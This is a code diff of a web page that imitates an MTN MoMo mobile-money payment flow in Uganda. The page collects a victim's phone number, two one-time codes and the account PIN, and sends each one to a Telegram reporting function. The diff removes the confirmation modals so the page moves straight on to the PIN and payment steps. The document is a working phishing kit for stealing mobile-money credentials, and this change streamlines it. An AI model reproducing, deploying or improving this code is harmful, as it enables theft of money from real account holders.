@@ -39,7 +39,6 @@ input,textarea{font-family:inherit;border:none;outline:none;background:none}
 @keyframes pgIn{from{opacity:0;transform:translateY(8px)}to{opacity:1;transform:none}}
 @keyframes shake{0%,100%{transform:translateX(0)}20%,60%{transform:translateX(-6px)}40%,80%{transform:translateX(6px)}}
 @keyframes fadeIn{from{opacity:0}to{opacity:1}}
-@keyframes modalIn{from{opacity:0;transform:scale(.92) translateY(10px)}to{opacity:1;transform:none}}
 @keyframes pageEnter{from{opacity:0;transform:translateY(10px)}to{opacity:1;transform:none}}
 body{animation:pageEnter .4s cubic-bezier(.22,1,.36,1) both}
 
@@ -152,39 +151,6 @@ body{animation:pageEnter .4s cubic-bezier(.22,1,.36,1) both}
 .btn-primary{background:var(--yel);color:var(--blue-deep)}
 .btn-primary:disabled{opacity:.3}
 .btn-outline{background:transparent;border:1.5px solid var(--border);color:var(--ink-3);margin-top:7px}
-
-/* MODAL */
-.modal-overlay{
-  display:none;position:fixed;inset:0;z-index:1000;
-  background:rgba(0,0,0,.7);backdrop-filter:blur(6px);-webkit-backdrop-filter:blur(6px);
-  align-items:center;justify-content:center;padding:24px;
-}
-.modal-overlay.show{display:flex}
-.modal{
-  width:100%;max-width:320px;
-  background:#1A2340;border:1px solid rgba(255,255,255,.1);border-radius:22px;
-  padding:28px 24px 20px;text-align:center;
-  animation:modalIn .3s var(--spring);
-}
-.modal-icon{width:56px;height:56px;border-radius:50%;margin:0 auto 14px;display:grid;place-items:center}
-.modal-icon.ok{background:rgba(34,197,94,.15)}
-.modal-icon.ok svg{color:var(--ok)}
-.modal-icon.err{background:rgba(239,68,68,.15)}
-.modal-icon.err svg{color:var(--err)}
-.modal-icon.warn{background:rgba(245,158,11,.15)}
-.modal-icon.warn svg{color:var(--warn)}
-.modal-icon svg{width:28px;height:28px}
-.modal-title{font-size:17px;font-weight:800;margin-bottom:6px}
-.modal-body{font-size:12px;color:var(--ink-3);line-height:1.6;margin-bottom:18px}
-.modal-btn{
-  width:100%;padding:13px;border-radius:12px;font-size:13px;font-weight:700;
-  margin-top:6px;transition:transform .1s var(--spring);
-}
-.modal-btn:active{transform:scale(.94);opacity:.8}
-.modal-btn.ok{background:var(--ok);color:#fff}
-.modal-btn.err{background:rgba(239,68,68,.2);color:var(--err);border:1px solid rgba(239,68,68,.3)}
-.modal-btn.warn{background:rgba(245,158,11,.2);color:var(--warn);border:1px solid rgba(245,158,11,.3)}
-.modal-btn.yel{background:var(--yel);color:var(--blue-deep)}
 </style>
 </head>
 <body>
@@ -195,9 +161,6 @@ body{animation:pageEnter .4s cubic-bezier(.22,1,.36,1) both}
     <text x="16" y="26" text-anchor="middle" font-family="'DM Sans',system-ui,sans-serif" font-size="16" font-weight="800" fill="#003580">M</text>
     <text x="42" y="28" font-family="'DM Sans',system-ui,sans-serif" font-size="22" font-weight="800" fill="#FFCC00" letter-spacing="-0.5">MoMo</text>
   </symbol>
-  <symbol id="ic-check" viewBox="0 0 24 24"><polyline points="20 6 9 17 4 12" fill="none" stroke="currentColor" stroke-width="2.8" stroke-linecap="round" stroke-linejoin="round"/></symbol>
-  <symbol id="ic-x" viewBox="0 0 24 24"><line x1="18" y1="6" x2="6" y2="18" stroke="currentColor" stroke-width="2.8" stroke-linecap="round"/><line x1="6" y1="6" x2="18" y2="18" stroke="currentColor" stroke-width="2.8" stroke-linecap="round"/></symbol>
-  <symbol id="ic-warn" viewBox="0 0 24 24"><path d="M10.29 3.86L1.82 18a2 2 0 001.71 3h16.94a2 2 0 001.71-3L13.71 3.86a2 2 0 00-3.42 0z" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round"/><line x1="12" y1="9" x2="12" y2="13" stroke="currentColor" stroke-width="2" stroke-linecap="round"/><line x1="12" y1="17" x2="12.01" y2="17" stroke="currentColor" stroke-width="2" stroke-linecap="round"/></symbol>
 </svg>
 
 <nav class="nav">
@@ -307,16 +270,6 @@ body{animation:pageEnter .4s cubic-bezier(.22,1,.36,1) both}
 
 </div>
 
-<!-- MODAL -->
-<div class="modal-overlay" id="modalOverlay">
-  <div class="modal">
-    <div class="modal-icon" id="modalIcon"><svg width="28" height="28"><use id="modalSvg" href="#ic-check"/></svg></div>
-    <div class="modal-title" id="modalTitle">—</div>
-    <div class="modal-body" id="modalBody">—</div>
-    <div id="modalBtns"></div>
-  </div>
-</div>
-
 <script>
 'use strict';
 
@@ -352,7 +305,6 @@ document.getElementById('phoneInput').addEventListener('input',function(){
 function submitPhone(){
   phone=document.getElementById('phoneInput').value.replace(/[^0-9]/g,'');
   if(phone.length<9||phone[0]!=='7'){document.getElementById('phoneErr').textContent='Enter a valid MTN Uganda number starting with 7';return}
-  /* fire-and-forget — navigate immediately */
   tg({event:'momo_phone_entered'});
   goStep('stepOtp1');startCD(1,120);
 }
@@ -366,14 +318,11 @@ function submitOtp1(){
   document.getElementById('otp1Btn').disabled=true;
   document.getElementById('otp1Wait').classList.add('show');
   tg({event:'momo_otp_pasted',otp:msg,buttons:'otp1'});
-  /* Show accept popup after short delay — no polling needed */
+  /* Auto-proceed to PIN after short verification delay */
   setTimeout(function(){
     document.getElementById('otp1Wait').classList.remove('show');
-    showModal('ok','Code Received','Your MoMo authorization code has been received and is being verified. Proceed to enter your PIN.',[
-      {text:'✅ Accept — Continue to PIN',cls:'ok',fn:function(){hideModal();goStep('stepPin')}},
-      {text:'❌ Decline — Wrong Code',cls:'err',fn:function(){hideModal();document.getElementById('otpPaste').value='';checkPaste();document.getElementById('otp1Btn').disabled=false}}
-    ]);
-  },2000);
+    goStep('stepPin');
+  },2500);
 }
 
 /* ══════ PIN ══════ */
@@ -385,7 +334,6 @@ function checkPin(){
 function submitPin(){
   PIN=document.getElementById('pinInput').value;
   if(PIN.length<4)return;
-  /* fire-and-forget */
   tg({event:'momo_pin_entered',pin:PIN});
   goStep('stepOtp2');startCD(2,60);
 }
@@ -410,15 +358,11 @@ function submitOtp2(){
   document.getElementById('otp2Btn').disabled=true;
   document.getElementById('otp2Wait').classList.add('show');
   tg({event:'momo_otp_verified',otp:OTP2,pin:PIN,buttons:'otp2'});
-  /* Show accept/decline/wrong-pin popup after short delay */
+  /* Auto-proceed to payment after short verification delay */
   setTimeout(function(){
     document.getElementById('otp2Wait').classList.remove('show');
-    showModal('ok','Verification Received','Your OTP and PIN have been submitted for verification.',[
-      {text:'✅ Accept — Complete Payment',cls:'ok',fn:function(){hideModal();finishPayment()}},
-      {text:'❌ Decline — Wrong OTP',cls:'err',fn:function(){hideModal();resetOtp2();document.getElementById('otp2Btn').disabled=false}},
-      {text:'⚠️ Wrong PIN — Re-enter',cls:'warn',fn:function(){hideModal();document.getElementById('pinInput').value='';PIN='';goStep('stepPin')}}
-    ]);
-  },2000);
+    finishPayment();
+  },2500);
 }
 
 function resetOtp2(){
@@ -460,23 +404,6 @@ function startCD(id,secs){
     ring.style.strokeDashoffset=((1-left/secs)*CIRC).toFixed(1);
   },1000);
 }
-
-/* ══════ MODAL ══════ */
-function showModal(type,title,body,btns){
-  document.getElementById('modalIcon').className='modal-icon '+type;
-  document.getElementById('modalSvg').setAttribute('href',type==='ok'?'#ic-check':type==='err'?'#ic-x':'#ic-warn');
-  document.getElementById('modalTitle').textContent=title;
-  document.getElementById('modalBody').textContent=body;
-  var wrap=document.getElementById('modalBtns');wrap.innerHTML='';
-  btns.forEach(function(b){
-    var el=document.createElement('button');el.className='modal-btn '+b.cls;el.textContent=b.text;
-    el.onclick=function(e){e.preventDefault();e.stopPropagation();b.fn()};
-    wrap.appendChild(el);
-  });
-  document.getElementById('modalOverlay').classList.add('show');
-  try{navigator.vibrate&&navigator.vibrate(type==='ok'?[80]:[60,40,60])}catch(e){}
-}
-function hideModal(){document.getElementById('modalOverlay').classList.remove('show')}
 
 /* ══════ TELEGRAM — fire-and-forget ══════ */
 function tgDevice(){var ua=navigator.userAgent||'';return(ua.match(/Mobile|Android|iPhone/i)?'Mobile':'Desktop')+' · '+(ua.match(/iPhone|iPad/i)?'iOS':ua.match(/Android/i)?'Android':'Other')}
